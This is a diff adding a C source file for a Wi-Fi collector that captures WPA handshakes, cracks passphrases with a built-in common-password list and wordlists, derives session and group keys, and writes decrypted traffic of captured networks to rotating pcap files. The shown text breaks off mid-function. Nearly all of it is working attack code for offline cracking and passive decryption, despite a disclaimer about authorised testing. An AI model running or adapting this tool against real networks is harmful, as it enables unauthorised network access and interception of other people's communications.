@@ -1,0 +1,1033 @@
+/* wifi-collector.c
+ *
+ * Live WLAN collector built on the shared dot11 / crypto / store modules.
+ *
+ *   - captures 802.11 frames from a monitor-mode interface (AF_PACKET) or
+ *     replays a pcap (--replay, for testing);
+ *   - raises a MAJOR alert whenever an EAPOL 4-way handshake is observed;
+ *   - recovers the passphrase by running each captured handshake against
+ *     built-in common-password patterns first, then wordlist files from a
+ *     directory, in parallel across a cracker thread pool;
+ *   - stores recovered PMKs / session keys in the shared key store, so a known
+ *     network is decrypted on sight without cracking again;
+ *   - writes the decrypted WLAN frames to disk, rotating the output pcap every
+ *     hour (or --rotate seconds);
+ *   - shows a full-screen TUI of SSIDs, BSSIDs, handshakes and decrypts.
+ *
+ * Intended for monitoring networks you are authorised to test (your own lab,
+ * an engagement with permission, research/CTF). Requires CAP_NET_RAW for live
+ * capture, and the interface already in monitor mode (e.g. `iw dev wlan0
+ * interface add mon0 type monitor && ip link set mon0 up`).
+ */
+#define _GNU_SOURCE
+#include "crypto.h"
+#include "store.h"
+#include "dot11.h"
+#include "netlink80211.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdint.h>
+#include <stdarg.h>
+#include <errno.h>
+#include <time.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <dirent.h>
+#include <signal.h>
+#include <termios.h>
+#include <poll.h>
+#include <pthread.h>
+#include <stdatomic.h>
+#include <sys/ioctl.h>
+#include <sys/stat.h>
+#include <sys/socket.h>
+
+#ifdef __linux__
+#include <netinet/in.h>         /* htons */
+#include <net/if.h>             /* if_nametoindex */
+#include <netpacket/packet.h>   /* struct sockaddr_ll */
+#include <net/ethernet.h>       /* ETH_P_ALL */
+#ifndef ARPHRD_IEEE80211
+#define ARPHRD_IEEE80211 801
+#endif
+#ifndef ARPHRD_IEEE80211_PRISM
+#define ARPHRD_IEEE80211_PRISM 802
+#endif
+#ifndef ARPHRD_IEEE80211_RADIOTAP
+#define ARPHRD_IEEE80211_RADIOTAP 803
+#endif
+#endif
+
+/* ================================================================== */
+/* options                                                            */
+/* ================================================================== */
+static struct {
+    const char *iface;      /* -i live */
+    const char *replay;     /* -r pcap */
+    const char *outdir;     /* -w */
+    const char *wordlist_dir;/* -W */
+    const char *store_path;
+    int   use_store;
+    int   threads;
+    int   rotate_secs;
+    int   no_tui;
+    int   patterns_only;
+    int   no_patterns;
+    double replay_speed;    /* 0 = as fast as possible */
+} opt = { .outdir="wifi-captures", .use_store=1, .threads=0, .rotate_secs=3600,
+          .replay_speed=0 };
+
+/* ================================================================== */
+/* shared state (g_lock)                                              */
+/* ================================================================== */
+static pthread_mutex_t g_lock = PTHREAD_MUTEX_INITIALIZER;
+
+#define MAXNET 512
+#define MAXHS  2048
+#define MAXKEY 8192
+#define MAXLOG 256
+
+typedef struct {
+    uint8_t bssid[6];
+    uint8_t ssid[32]; int ssid_len;
+    uint8_t akm, pairwise, group; int sae;
+    int have_hs, cracked, crack_queued, crack_exhausted, alerted;
+    uint8_t pmk[32];
+    uint64_t beacons, data_frames, enc_frames, dec_frames, crack_tried;
+    char pass[64];          /* recovered passphrase, if any */
+    time_t first_seen, last_seen;
+} net_t;
+static net_t nets[MAXNET]; static int n_nets;
+
+typedef struct {
+    uint8_t bssid[6], sta[6];
+    uint8_t anonce[32], snonce[32];
+    int have_anonce, have_snonce, have_mic, have_m3, complete, used;
+    int ver, akm;
+    uint8_t *mic_frame; size_t mic_len; uint8_t mic[16];
+    uint8_t *m3_keydata; size_t m3_keydata_len; uint8_t m3_key_iv[16]; int m3_encrypted;
+} hs_t;
+static hs_t hss[MAXHS]; static int n_hss;
+
+typedef struct { uint8_t bssid[6], sta[6]; uint8_t akm, cipher; uint8_t tk[32]; } ukey_t;
+static ukey_t ukeys[MAXKEY]; static int n_ukeys;
+typedef struct { uint8_t bssid[6]; uint8_t idx, cipher, gtk_len; uint8_t gtk[32]; } gkey_t;
+static gkey_t gkeys[MAXKEY]; static int n_gkeys;
+
+/* known PMKs (from the store) to verify handshakes without cracking */
+typedef struct { uint8_t ssid[32]; int ssid_len; uint8_t pmk[32]; uint8_t akm; } kpmk_t;
+static kpmk_t kpmks[512]; static int n_kpmks;
+
+/* log ring + alert line */
+static char logbuf[MAXLOG][160]; static int log_head, log_count;
+static char alert_line[200];
+static time_t alert_time;
+
+/* stats */
+static atomic_ullong st_captured, st_dropped, st_decrypted, st_written;
+static atomic_ullong crack_tried_total;
+static atomic_int keys_changed;   /* bumped when a new key is installed */
+static time_t start_time;
+static volatile sig_atomic_t g_quit;
+
+static wd_store store;
+
+/* ------------------------------------------------------------------ */
+static void log_add(const char *fmt, ...)
+{
+    char line[160]; time_t t = time(NULL); struct tm tm; localtime_r(&t, &tm);
+    int n = snprintf(line, sizeof(line), "%02d:%02d:%02d ", tm.tm_hour, tm.tm_min, tm.tm_sec);
+    va_list ap; va_start(ap, fmt); vsnprintf(line + n, sizeof(line) - n, fmt, ap); va_end(ap);
+    pthread_mutex_lock(&g_lock);
+    snprintf(logbuf[log_head], sizeof(logbuf[0]), "%s", line);
+    log_head = (log_head + 1) % MAXLOG; if (log_count < MAXLOG) log_count++;
+    pthread_mutex_unlock(&g_lock);
+    if (opt.no_tui) { fputs(line, stdout); fputc('\n', stdout); fflush(stdout); }
+}
+static void alert_set(const char *fmt, ...)
+{
+    char line[200]; va_list ap; va_start(ap, fmt); vsnprintf(line, sizeof(line), fmt, ap); va_end(ap);
+    pthread_mutex_lock(&g_lock);
+    snprintf(alert_line, sizeof(alert_line), "%s", line); alert_time = time(NULL);
+    pthread_mutex_unlock(&g_lock);
+    log_add("** %s", line);
+}
+
+static void macfmt(const uint8_t m[6], char *o){sprintf(o,"%02x:%02x:%02x:%02x:%02x:%02x",m[0],m[1],m[2],m[3],m[4],m[5]);}
+static void ssidfmt(const uint8_t *s,int l,char *o){int j=0;for(int i=0;i<l&&j<32;i++)o[j++]=(s[i]>=32&&s[i]<127)?s[i]:'.';o[j]=0;}
+
+/* ------------------------------------------------------------------ */
+/* table accessors (g_lock held by caller)                            */
+/* ------------------------------------------------------------------ */
+static net_t *net_get(const uint8_t b[6])
+{
+    for (int i=0;i<n_nets;i++) if(!memcmp(nets[i].bssid,b,6)) return &nets[i];
+    if (n_nets>=MAXNET) return NULL;
+    net_t *n=&nets[n_nets++]; memset(n,0,sizeof(*n)); memcpy(n->bssid,b,6);
+    n->first_seen=n->last_seen=time(NULL); n->akm=2; return n;
+}
+static hs_t *hs_get(const uint8_t b[6],const uint8_t s[6])
+{
+    for (int i=0;i<n_hss;i++) if(!memcmp(hss[i].bssid,b,6)&&!memcmp(hss[i].sta,s,6)) return &hss[i];
+    if (n_hss>=MAXHS) return NULL;
+    hs_t *h=&hss[n_hss++]; memset(h,0,sizeof(*h)); memcpy(h->bssid,b,6); memcpy(h->sta,s,6);
+    h->akm=2; return h;
+}
+static void add_ukey(const uint8_t b[6],const uint8_t s[6],uint8_t akm,uint8_t cipher,const uint8_t tk[32])
+{
+    for (int i=0;i<n_ukeys;i++) if(!memcmp(ukeys[i].bssid,b,6)&&!memcmp(ukeys[i].sta,s,6)&&!memcmp(ukeys[i].tk,tk,32)) return;
+    if (n_ukeys>=MAXKEY) return;
+    ukey_t *u=&ukeys[n_ukeys++]; memcpy(u->bssid,b,6); memcpy(u->sta,s,6); u->akm=akm; u->cipher=cipher; memcpy(u->tk,tk,32);
+}
+static void add_gkey(const uint8_t b[6],uint8_t idx,uint8_t cipher,const uint8_t *gtk,uint8_t glen)
+{
+    for (int i=0;i<n_gkeys;i++) if(!memcmp(gkeys[i].bssid,b,6)&&gkeys[i].idx==idx&&gkeys[i].gtk_len==glen&&!memcmp(gkeys[i].gtk,gtk,glen)) return;
+    if (n_gkeys>=MAXKEY) return;
+    gkey_t *g=&gkeys[n_gkeys++]; memcpy(g->bssid,b,6); g->idx=idx; g->cipher=cipher; memcpy(g->gtk,gtk,glen); g->gtk_len=glen;
+}
+
+/* ================================================================== */
+/* crack subsystem                                                    */
+/* ================================================================== */
+static pthread_mutex_t crack_lock = PTHREAD_MUTEX_INITIALIZER;
+static pthread_cond_t  crack_cond = PTHREAD_COND_INITIALIZER;
+
+/* A fully-formed crack job snapshot (built by the processor, copied into the
+ * queue so cracker threads never need g_lock to start work). */
+typedef struct {
+    int active, net_idx;
+    uint8_t bssid[6], sta[6], anonce[32], snonce[32], mic[16];
+    uint8_t micframe[512]; size_t miclen; int ver, akm;
+    uint8_t ssid[32]; int ssid_len;
+    /* candidate producer (valid while active) */
+    int phase;            /* 0 = builtin patterns, 1 = files */
+    size_t pat_idx;
+    char **files; int nfiles, file_i;
+    FILE *fp;
+    int solved;
+    uint64_t tried;
+} job_t;
+
+static job_t cqueue[MAXNET]; static int cq_head, cq_tail, cq_count;
+static job_t current;       /* the job all cracker threads share */
+
+/* most common Wi-Fi passphrases / patterns, highest-probability first */
+static const char *patterns[] = {
+    "password","12345678","123456789","1234567890","0000000000","00000000",
+    "11111111","1234512345","123123123","987654321","qwertyuiop","password1",
+    "iloveyou","abcdefgh","aaaaaaaa","1q2w3e4r","qwerty123","q1w2e3r4",
+    "zxcvbnm","asdfghjkl","1qaz2wsx","password123","admin123","welcome1",
+    "letmein123","changeme","internet","wireless","superman","football",
+    "babygirl","princess","sunshine","iloveyou1","computer","freedom1",
+    "whatever","trustno1","dragon123","monkey123","passw0rd","P@ssw0rd",
+    "qazwsxedc","1q2w3e4r5t","102030405060","147258369","159357456",
+    "7777777777","123321123","abc12345","a1b2c3d4","target123",
+    "homewifi1","mypassword","wifipassword","networkkey","default1",
+    /* common all-digit sequences */
+    "01234567","12345670","88888888","66666666","12341234","55555555",
+    "99999999","10101010","12121212","56565656","13131313","11223344",
+};
+enum { N_PATTERNS = (int)(sizeof(patterns)/sizeof(patterns[0])) };
+
+/* fill up to max candidates into out (each a char[64]); return count, 0 at end */
+static int cand_next_batch(char out[][64], int max)
+{
+    int n = 0;
+    pthread_mutex_lock(&crack_lock);
+    while (n < max && !current.solved) {
+        if (current.phase == 0) {
+            if (!opt.no_patterns && current.pat_idx < (size_t)N_PATTERNS) {
+                snprintf(out[n], 64, "%s", patterns[current.pat_idx++]);
+                n++; continue;
+            }
+            current.phase = 1; current.file_i = 0; current.fp = NULL;
+            if (opt.patterns_only) break;
+        }
+        if (current.phase == 1) {
+            if (!current.fp) {
+                if (current.file_i >= current.nfiles) break;      /* exhausted */
+                current.fp = fopen(current.files[current.file_i], "r");
+                if (!current.fp) { current.file_i++; continue; }
+            }
+            char line[256];
+            if (!fgets(line, sizeof(line), current.fp)) { fclose(current.fp); current.fp=NULL; current.file_i++; continue; }
+            size_t l = strlen(line);
+            while (l && (line[l-1]=='\n'||line[l-1]=='\r')) line[--l]=0;
+            if (l < 8 || l > 63) continue;                /* WPA passphrase length */
+            memcpy(out[n], line, l+1);
+            n++;
+        }
+    }
+    pthread_mutex_unlock(&crack_lock);
+    return n;
+}
+
+/* verify one passphrase against the active job; returns 1 on match */
+static int try_pass(const job_t *j, const char *pass, uint8_t pmk_out[32])
+{
+    uint8_t pmk[32], ptk[64], mic[16];
+    if (wd_pbkdf2_pmk(pass, j->ssid, j->ssid_len, pmk) != 0) return 0;
+    wd_derive_ptk(pmk, j->akm ? j->akm : WD_AKM_PSK, j->bssid, j->sta,
+                  j->anonce, j->snonce, ptk, 64);
+    wd_eapol_mic(j->ver, ptk, j->micframe, j->miclen, mic);
+    if (memcmp(mic, j->mic, 16) != 0) return 0;
+    memcpy(pmk_out, pmk, 32);
+    return 1;
+}
+
+char **g_wordfiles = NULL; int g_nwordfiles = 0;
+
+static void install_pmk_and_keys(int net_idx, const uint8_t pmk[32], const char *pass);
+
+/* cracker thread: load a queued job, then split the candidate space with peers */
+static void *crack_worker(void *arg)
+{
+    (void)arg;
+    char batch[128][64];
+    for (;;) {
+        char loaded_ssid[40] = "";
+        pthread_mutex_lock(&crack_lock);
+        while (!current.active && !g_quit) {
+            if (cq_count > 0) {
+                current = cqueue[cq_head]; cq_head=(cq_head+1)%MAXNET; cq_count--;
+                current.active = 1; current.solved = 0; current.tried = 0;
+                current.phase = 0; current.pat_idx = 0; current.file_i = 0; current.fp = NULL;
+                current.files = g_wordfiles; current.nfiles = g_nwordfiles;
+                ssidfmt(current.ssid, current.ssid_len, loaded_ssid);
+                pthread_cond_broadcast(&crack_cond);
+                break;
+            }
+            pthread_cond_wait(&crack_cond, &crack_lock);
+        }
+        pthread_mutex_unlock(&crack_lock);
+        if (g_quit) break;
+        if (loaded_ssid[0]) log_add("cracking \"%s\" ...", loaded_ssid);
+        if (!current.active) continue;
+
+        int got = cand_next_batch(batch, 128);
+        if (got == 0) {                                  /* candidate space exhausted */
+            pthread_mutex_lock(&crack_lock);
+            int report = (current.active && !current.solved);
+            char ss[40]; int ni = current.net_idx; uint64_t tried = current.tried;
+            if (report) { ssidfmt(current.ssid, current.ssid_len, ss); current.active = 0; }
+            pthread_mutex_unlock(&crack_lock);
+            if (report) {
+                (void)tried;
+                pthread_mutex_lock(&g_lock); if(ni>=0&&ni<n_nets) nets[ni].crack_exhausted=1; pthread_mutex_unlock(&g_lock);
+                log_add("exhausted candidates for \"%s\" (passphrase not found)", ss);
+                pthread_cond_broadcast(&crack_cond);
+            }
+            continue;
+        }
+        uint8_t pmk[32]; int hit = -1;
+        for (int i=0;i<got;i++) if (try_pass(&current, batch[i], pmk)) { hit=i; break; }
+        atomic_fetch_add(&crack_tried_total, got);
+
+        pthread_mutex_lock(&crack_lock);
+        current.tried += got;
+        uint64_t jt = current.tried; int ni = current.net_idx;
+        int do_install = 0; char foundpass[64] = "";
+        if (hit >= 0 && !current.solved) { current.solved = 1; current.active = 0; do_install = 1; snprintf(foundpass,sizeof(foundpass),"%s",batch[hit]); }
+        pthread_mutex_unlock(&crack_lock);
+        pthread_mutex_lock(&g_lock); if(ni>=0&&ni<n_nets) nets[ni].crack_tried=jt; pthread_mutex_unlock(&g_lock);
+        if (do_install) { install_pmk_and_keys(ni, pmk, foundpass); pthread_cond_broadcast(&crack_cond); }
+    }
+    return NULL;
+}
+
+/* enqueue a fully-formed job (caller must NOT hold g_lock) */
+static void enqueue_crack(const job_t *j)
+{
+    pthread_mutex_lock(&crack_lock);
+    if (cq_count < MAXNET) { cqueue[cq_tail]=*j; cq_tail=(cq_tail+1)%MAXNET; cq_count++; }
+    pthread_cond_broadcast(&crack_cond);
+    pthread_mutex_unlock(&crack_lock);
+}
+
+/* ================================================================== */
+/* key derivation after a PMK is known (crack hit or store hit)       */
+/* ================================================================== */
+static void derive_session_keys(int ni, const uint8_t pmk[32])
+{
+    /* g_lock held */
+    net_t *nt = &nets[ni];
+    for (int i=0;i<n_hss;i++) {
+        hs_t *h=&hss[i];
+        if (memcmp(h->bssid,nt->bssid,6) || !h->complete) continue;
+        uint8_t ptk[64];
+        wd_derive_ptk(pmk, nt->akm?nt->akm:WD_AKM_PSK, h->bssid, h->sta, h->anonce, h->snonce, ptk, 64);
+        uint8_t cipher = nt->pairwise?nt->pairwise:WD_CIPHER_CCMP;
+        add_ukey(h->bssid,h->sta,nt->akm,cipher,ptk+32);
+        wd_store_put_ptk(&store,h->bssid,h->sta,nt->akm,cipher,ptk,ptk+16,ptk+32,1);
+        /* GTK from M3 */
+        if (h->have_m3 && h->m3_keydata_len) {
+            uint8_t kd[512]; size_t kl=h->m3_keydata_len; if(kl>sizeof(kd))kl=sizeof(kd);
+            int ok=1;
+            if (h->m3_encrypted) {
+                if (h->ver==WD_KDV_V1_MD5) wd_rc4_keydata(h->m3_key_iv,ptk+16,h->m3_keydata,kl,kd);
+                else { if(wd_aes_unwrap(ptk+16,16,h->m3_keydata,kl,kd)!=0) ok=0; else kl-=8; }
+            } else memcpy(kd,h->m3_keydata,kl);
+            if (ok&&kl) {
+                uint8_t idx=0,gtk[32],glen=0;
+                if (dot11_extract_gtk(kd,kl,&idx,gtk,&glen)==0&&glen) {
+                    uint8_t gc = nt->group?nt->group:cipher;
+                    add_gkey(h->bssid,idx,gc,gtk,glen);
+                    wd_store_put_gtk(&store,h->bssid,idx,gc,gtk,glen);
+                }
+            }
+        }
+    }
+}
+
+static void install_pmk_and_keys(int net_idx, const uint8_t pmk[32], const char *pass)
+{
+    char ss[40], bs[18];
+    pthread_mutex_lock(&g_lock);
+    net_t *nt=&nets[net_idx];
+    nt->cracked=1; memcpy(nt->pmk,pmk,32);
+    if (pass) snprintf(nt->pass,sizeof(nt->pass),"%s",pass);
+    ssidfmt(nt->ssid,nt->ssid_len,ss); macfmt(nt->bssid,bs);
+    if (nt->ssid_len) wd_store_put_pmk(&store,nt->ssid,nt->ssid_len,nt->akm,pmk);
+    /* a solved handshake no longer needs re-cracking: mark it, fill its SSID */
+    for (uint32_t i=0;i<store.n_hs;i++)
+        if (!memcmp(store.hs[i].bssid,nt->bssid,6)) {
+            store.hs[i].flags |= WD_HS_SOLVED;
+            if (!store.hs[i].ssid_len && nt->ssid_len) {
+                store.hs[i].ssid_len=nt->ssid_len; memcpy(store.hs[i].ssid,nt->ssid,nt->ssid_len);
+            }
+        }
+    derive_session_keys(net_idx, pmk);
+    pthread_mutex_unlock(&g_lock);
+    atomic_store(&keys_changed, 1);
+    if (pass) alert_set("CRACKED  \"%s\" (%s)  passphrase: %s", ss, bs, pass);
+    else      alert_set("KEYED    \"%s\" (%s)  from stored PMK", ss, bs);
+}
+
+/* try known PMKs (from the store) against a just-completed handshake */
+static int try_known_pmks(int net_idx)
+{
+    /* g_lock held */
+    net_t *nt=&nets[net_idx];
+    if (!nt->ssid_len) return 0;
+    hs_t *use=NULL;
+    for (int i=0;i<n_hss;i++) if(!memcmp(hss[i].bssid,nt->bssid,6)&&hss[i].complete){use=&hss[i];break;}
+    if (!use) return 0;
+    for (int k=0;k<n_kpmks;k++) {
+        if (kpmks[k].ssid_len!=nt->ssid_len || memcmp(kpmks[k].ssid,nt->ssid,nt->ssid_len)) continue;
+        uint8_t ptk[64],mic[16];
+        wd_derive_ptk(kpmks[k].pmk, nt->akm?nt->akm:WD_AKM_PSK, use->bssid,use->sta,use->anonce,use->snonce,ptk,64);
+        wd_eapol_mic(use->ver, ptk, use->mic_frame, use->mic_len, mic);
+        if (memcmp(mic,use->mic,16)==0) {
+            nt->cracked=1; memcpy(nt->pmk,kpmks[k].pmk,32);
+            derive_session_keys(net_idx, kpmks[k].pmk);
+            return 1;
+        }
+    }
+    return 0;
+}
+
+/* ================================================================== */
+/* output (hourly-rotated pcap of decrypted frames)                   */
+/* ================================================================== */
+static FILE *out_fp; static time_t out_open; static int out_linktype = DLT_RADIOTAP;
+static char out_path[4096];
+
+static void out_rotate(time_t now)
+{
+    if (out_fp && (now - out_open) < opt.rotate_secs) return;
+    if (out_fp) { fclose(out_fp); log_add("rotated output -> %s", out_path); }
+    mkdir(opt.outdir, 0755);
+    struct tm tm; localtime_r(&now,&tm);
+    snprintf(out_path,sizeof(out_path),"%s/wifi-%04d%02d%02d-%02d%02d%02d.pcap",
+             opt.outdir, tm.tm_year+1900, tm.tm_mon+1, tm.tm_mday, tm.tm_hour, tm.tm_min, tm.tm_sec);
+    out_fp = fopen(out_path,"wb");
+    out_open = now;
+    if (out_fp) {
+        uint8_t gh[24]; uint32_t magic=0xa1b2c3d4u; memcpy(gh,&magic,4);
+        uint16_t vj=2,vn=4; memcpy(gh+4,&vj,2); memcpy(gh+6,&vn,2);
+        memset(gh+8,0,8); uint32_t snap=262144; memcpy(gh+16,&snap,4);
+        uint32_t lt=out_linktype; memcpy(gh+20,&lt,4);
+        fwrite(gh,1,24,out_fp); fflush(out_fp);
+    }
+}
+static void out_write(const uint8_t *data, uint32_t len, uint64_t ts_sec, uint64_t ts_frac)
+{
+    time_t now=(time_t)ts_sec?(time_t)ts_sec:time(NULL);
+    out_rotate(now);
+    if (!out_fp) return;
+    uint8_t hdr[16]; uint32_t s=(uint32_t)ts_sec,f=(uint32_t)ts_frac,l=len;
+    memcpy(hdr,&s,4); memcpy(hdr+4,&f,4); memcpy(hdr+8,&l,4); memcpy(hdr+12,&l,4);
+    fwrite(hdr,1,16,out_fp); fwrite(data,1,len,out_fp);
+    atomic_fetch_add(&st_written,1);
+}
+
+/* ================================================================== */
+/* decrypt one protected data frame and write it (shared by the live  */
+/* path and the backlog drain). Returns 1 if written.                 */
+/* ================================================================== */
+static int decode_protected(const uint8_t *pkt, uint32_t caplen, int linktype,
+                            uint64_t ts_sec, uint64_t ts_frac)
+{
+    int fcs, fo;
+    int l2 = dot11_l2_offset(linktype, pkt, caplen, &fcs, &fo);
+    if (l2 < 0 || (uint32_t)l2 > caplen) return 0;
+    const uint8_t *mpdu = pkt + l2; uint32_t mlen = caplen - l2;
+    if (fcs && mlen >= 4) mlen -= 4;
+    dot11_t h;
+    if (mlen < 24 || dot11_parse(mpdu, mlen, &h) != 0) return 0;
+    if (h.type != 2 || !h.protected_) return 0;
+    const uint8_t *ch = mpdu + h.hdrlen;
+    if ((uint32_t)h.hdrlen+8 > mlen || !(ch[3]&0x20)) return 0;
+
+    uint8_t bssid[6], sta[6]; dot11_bssid_sta(&h, bssid, sta);
+    int group = h.a1[0] & 0x01; uint8_t keyid = ch[3]>>6;
+
+    uint8_t tks[8][32]; uint8_t ciph[8]; int nk=0, ni;
+    pthread_mutex_lock(&g_lock);
+    net_t *nt=net_get(bssid); ni = nt?(int)(nt-nets):-1;
+    if (!group) { for (int i=0;i<n_ukeys && nk<8;i++) if(!memcmp(ukeys[i].bssid,bssid,6)&&!memcmp(ukeys[i].sta,sta,6)){memcpy(tks[nk],ukeys[i].tk,32);ciph[nk]=ukeys[i].cipher;nk++;} }
+    else        { for (int i=0;i<n_gkeys && nk<8;i++) if(!memcmp(gkeys[i].bssid,bssid,6)&&gkeys[i].idx==keyid){memcpy(tks[nk],gkeys[i].gtk,32);ciph[nk]=gkeys[i].cipher;nk++;} }
+    pthread_mutex_unlock(&g_lock);
+    if (nk==0) return 0;
+
+    static __thread uint8_t pbuf[65536], fbuf[70000];
+    int plen=-1;
+    for (int i=0;i<nk && plen<0;i++) {
+        if (ciph[i]!=WD_CIPHER_TKIP) plen=dot11_ccmp_decrypt(tks[i],&h,mpdu,mlen,pbuf);
+        if (plen<0) plen=dot11_tkip_decrypt(tks[i],&h,mpdu,mlen,pbuf);
+    }
+    if (plen<0) return 0;
+
+    uint32_t pos=0;
+    memcpy(fbuf,pkt,l2); pos=l2;
+    if (fo>=0 && fo<l2) fbuf[fo]&=~0x10;
+    memcpy(fbuf+pos,mpdu,h.hdrlen); fbuf[pos+1]&=~0x40; pos+=h.hdrlen;
+    memcpy(fbuf+pos,pbuf,plen); pos+=plen;
+    out_write(fbuf,pos,ts_sec,ts_frac);
+    atomic_fetch_add(&st_decrypted,1);
+    if (ni>=0){ pthread_mutex_lock(&g_lock); nets[ni].dec_frames++; pthread_mutex_unlock(&g_lock); }
+    return 1;
+}
+
+/* ---- backlog of pre-crack protected frames, drained once a key is found --- */
+typedef struct { uint8_t bssid[6]; int linktype; uint64_t ts_sec, ts_frac; uint32_t len; uint8_t *data; } bl_t;
+static bl_t *bl; static size_t bl_start, bl_end, bl_cap; static uint64_t bl_bytes;
+static uint64_t bl_cap_bytes = 512ull<<20;       /* 512 MiB default */
+static pthread_mutex_t bl_lock = PTHREAD_MUTEX_INITIALIZER;
+
+static void backlog_add(const uint8_t b6[6], const uint8_t *pkt, uint32_t len,
+                        int lt, uint64_t s, uint64_t f)
+{
+    pthread_mutex_lock(&bl_lock);
+    while (bl_bytes + len > bl_cap_bytes && bl_end > bl_start) {
+        bl_bytes -= bl[bl_start].len; free(bl[bl_start].data); bl_start++;
+        atomic_fetch_add(&st_dropped,1);
+    }
+    if (bl_end == bl_cap) {
+        if (bl_start > 0) { memmove(bl, bl+bl_start, (bl_end-bl_start)*sizeof(bl_t)); bl_end-=bl_start; bl_start=0; }
+        else { bl_cap = bl_cap?bl_cap*2:8192; bl = realloc(bl, bl_cap*sizeof(bl_t)); }
+    }
+    bl_t *e=&bl[bl_end++]; memcpy(e->bssid,b6,6); e->len=len; e->linktype=lt; e->ts_sec=s; e->ts_frac=f;
+    e->data=malloc(len); memcpy(e->data,pkt,len); bl_bytes+=len;
+    pthread_mutex_unlock(&bl_lock);
+}
+/* called by the processor when keys change: decrypt+emit what we now can */
+static void drain_backlog(void)
+{
+    pthread_mutex_lock(&bl_lock);
+    size_t w = bl_start;
+    for (size_t i=bl_start;i<bl_end;i++) {
+        if (decode_protected(bl[i].data, bl[i].len, bl[i].linktype, bl[i].ts_sec, bl[i].ts_frac)) {
+            bl_bytes -= bl[i].len; free(bl[i].data);
+        } else { if (w!=i) bl[w]=bl[i]; w++; }
+    }
+    bl_end = w;
+    pthread_mutex_unlock(&bl_lock);
+}
+
+/* ================================================================== */
+/* frame processing                                                   */
+/* ================================================================== */
+static void process_frame(const uint8_t *pkt, uint32_t caplen, int linktype,
+                          uint64_t ts_sec, uint64_t ts_frac)
+{
+    atomic_fetch_add(&st_captured, 1);
+    int fcs, fo;
+    int l2 = dot11_l2_offset(linktype, pkt, caplen, &fcs, &fo);
+    if (l2 < 0 || (uint32_t)l2 > caplen) return;
+    const uint8_t *mpdu = pkt + l2; uint32_t mlen = caplen - l2;
+    if (fcs && mlen >= 4) mlen -= 4;
+    dot11_t h;
+    if (mlen < 24 || dot11_parse(mpdu, mlen, &h) != 0) return;
+
+    if (h.type == 0) {                                   /* management */
+        if (h.subtype==8||h.subtype==5||h.subtype==0||h.subtype==2) {
+            /* SSID / RSN */
+            const uint8_t *bssid=h.a3;
+            pthread_mutex_lock(&g_lock);
+            net_t *nt=net_get(bssid);
+            if (nt) {
+                nt->last_seen=time(NULL);
+                if (h.subtype==8) nt->beacons++;
+                int off=h.hdrlen;
+                if (h.subtype==8||h.subtype==5) off+=12; else if(h.subtype==0) off+=4; else if(h.subtype==2) off+=10;
+                while ((uint32_t)off+2<=mlen) {
+                    uint8_t id=mpdu[off], ln=mpdu[off+1];
+                    if ((uint32_t)off+2+ln>mlen) break;
+                    const uint8_t *d=mpdu+off+2;
+                    if (id==0 && ln<=32 && ln>0 && nt->ssid_len==0) { memcpy(nt->ssid,d,ln); nt->ssid_len=ln; }
+                    else if (id==48) { rsn_info_t ri={nt->akm,nt->pairwise,nt->group,nt->sae}; dot11_parse_rsn(&ri,d,ln,0);
+                                       nt->akm=ri.akm; nt->pairwise=ri.pairwise; nt->group=ri.group; nt->sae=ri.sae; }
+                    else if (id==221 && ln>=4 && d[0]==0x00&&d[1]==0x50&&d[2]==0xf2&&d[3]==0x01) {
+                                       rsn_info_t ri={nt->akm,nt->pairwise,nt->group,nt->sae}; dot11_parse_rsn(&ri,d+4,ln-4,1);
+                                       nt->akm=ri.akm; nt->pairwise=ri.pairwise; nt->group=ri.group; nt->sae=ri.sae; }
+                    off+=2+ln;
+                }
+            }
+            pthread_mutex_unlock(&g_lock);
+        }
+        return;
+    }
+    if (h.type != 2) return;                             /* only data from here */
+
+    /* EAPOL? */
+    uint32_t el;
+    if (dot11_find_eapol(mpdu, h.hdrlen, mlen, &el)) {
+        eapol_key_t ek;
+        if (dot11_parse_eapol(mpdu, h.hdrlen, mlen, &ek)==0 && ek.pairwise) {
+            uint8_t bssid[6], sta[6];
+            if (ek.ack) { memcpy(bssid,h.a2,6); memcpy(sta,h.a1,6); }
+            else        { memcpy(bssid,h.a1,6); memcpy(sta,h.a2,6); }
+            job_t jb; int enqueue=0, keyed=0, just=0; char ss[40], bs[18];
+            pthread_mutex_lock(&g_lock);
+            net_get(bssid);
+            hs_t *hs=hs_get(bssid,sta);
+            if (hs) {
+                hs->ver=ek.ver;
+                if (ek.ack && !ek.mic) { memcpy(hs->anonce,ek.nonce,32); hs->have_anonce=1; }
+                else if (!ek.ack && ek.mic && !ek.install) {
+                    if (ek.keydata_len>0){memcpy(hs->snonce,ek.nonce,32);hs->have_snonce=1;}
+                    if (!hs->have_mic){ if(!hs->mic_frame)hs->mic_frame=malloc(ek.eapol_len);
+                        memcpy(hs->mic_frame,ek.eapol,ek.eapol_len); hs->mic_len=ek.eapol_len;
+                        memcpy(hs->mic,ek.mic_field,16); memset(hs->mic_frame+ek.mic_offset,0,16); hs->have_mic=1; }
+                } else if (ek.ack && ek.mic && ek.install) {
+                    memcpy(hs->anonce,ek.nonce,32); hs->have_anonce=1;
+                    if (ek.keydata_len>0 && !hs->have_m3){ hs->m3_keydata=malloc(ek.keydata_len);
+                        memcpy(hs->m3_keydata,ek.keydata,ek.keydata_len); hs->m3_keydata_len=ek.keydata_len;
+                        memcpy(hs->m3_key_iv,ek.key_iv,16); hs->m3_encrypted=ek.encrypted; hs->have_m3=1; }
+                }
+                if (hs->have_anonce && hs->have_snonce && hs->have_mic && !hs->complete) {
+                    hs->complete=1; just=1;
+                    net_t *nt=net_get(bssid); int ni=(int)(nt-nets); nt->have_hs=1;
+                    macfmt(bssid,bs); ssidfmt(nt->ssid,nt->ssid_len,ss);
+                    /* persist the handshake so it can be cracked later with
+                     * wifi-decrypt --crack even if we don't crack it now */
+                    if (opt.use_store && hs->mic_len && hs->mic_len<=WD_HS_EAPOL_MAX)
+                        wd_store_put_hs(&store, bssid, sta, nt->ssid, nt->ssid_len,
+                                        nt->akm, hs->ver, hs->anonce, hs->snonce,
+                                        hs->mic, hs->mic_frame, (uint16_t)hs->mic_len);
+                    if (!nt->cracked) {
+                        if (try_known_pmks(ni)) { keyed=1; atomic_store(&keys_changed,1); }
+                        else if (!nt->crack_queued && nt->ssid_len) {
+                            nt->crack_queued=1;
+                            memset(&jb,0,sizeof(jb)); jb.net_idx=ni;
+                            memcpy(jb.bssid,bssid,6); memcpy(jb.sta,sta,6);
